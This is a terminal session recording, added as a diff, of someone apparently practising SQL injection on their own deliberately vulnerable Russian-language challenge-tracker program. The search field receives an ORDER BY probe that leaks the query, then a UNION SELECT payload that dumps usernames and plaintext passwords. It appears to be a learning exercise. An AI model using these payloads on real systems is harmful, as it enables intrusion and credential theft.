@@ -1,0 +1,79 @@
+Script started on 2026-12-30 19:38:57+03:00 [COMMAND="python3 tracker_vulnerable.py" TERM="xterm-256color" TTY="/dev/pts/2" COLUMNS="212" LINES="47"]
+Please enter your username: God
+Please Enter your password: 777
+Hello God, your status is admin
+
+1 — найти задание
+2 — добавить решение
+3 — статистика
+0 — выход
+Выбор: 1
+Часть названия: ' ORDER BY 3--
+1st ORDER BY term out of range - should be between 1 and 2
+SELECT id, title FROM Challenges WHERE title LIKE '%' ORDER BY 3--%'
+
+1 — найти задание
+2 — добавить решение
+3 — статистика
+0 — выход
+Выбор: 1
+Часть названия: ' UNION SELECT username, password FROM Users--
+1 Lesson 1
+2 Lesson 2
+3 Lesson 3
+4 Lesson 4
+5 Lesson 5
+6 Lesson 6
+7 Lesson 7
+8 Lesson 8
+9 Lesson 9
+10 Lesson 10
+11 Lesson 11
+12 Lesson 12
+13 Lesson 13
+14 Lesson 14
+15 Lesson 15
+16 Lesson 16
+17 Lesson 17
+18 Lesson 18
+19 Основной курс
+20 Модуль INSERT и DELETE
+21 Natas 1
+22 Natas 2
+23 Natas 3
+24 Natas 4
+25 Natas 5
+26 Introduction to Web Applications
+27 Bandit 0
+28 Bandit 1
+29 Bandit 2
+30 Bandit 3
+31 Bandit 4
+32 Bandit 5
+33 Bandit 6
+34 Bandit 7
+35 Bandit 8
+36 Bandit 9
+37 Bandit 10
+38 Bandit 11
+39 Bandit 12
+40 Bandit 13
+41 Bandit 14
+42 Bandit 15
+43 Bandit 16
+44 Bandit 17
+45 Bandit 18
+46 Bandit 19
+47 Bandit 20
+48 SQL injection
+Edmur 12345
+God 777
+Test_user 54321
+
+1 — найти задание
+2 — добавить решение
+3 — статистика
+0 — выход
+Выбор: 0
+
+Script done on 2026-12-30 19:41:48+03:00 [COMMAND_EXIT_CODE="0"]
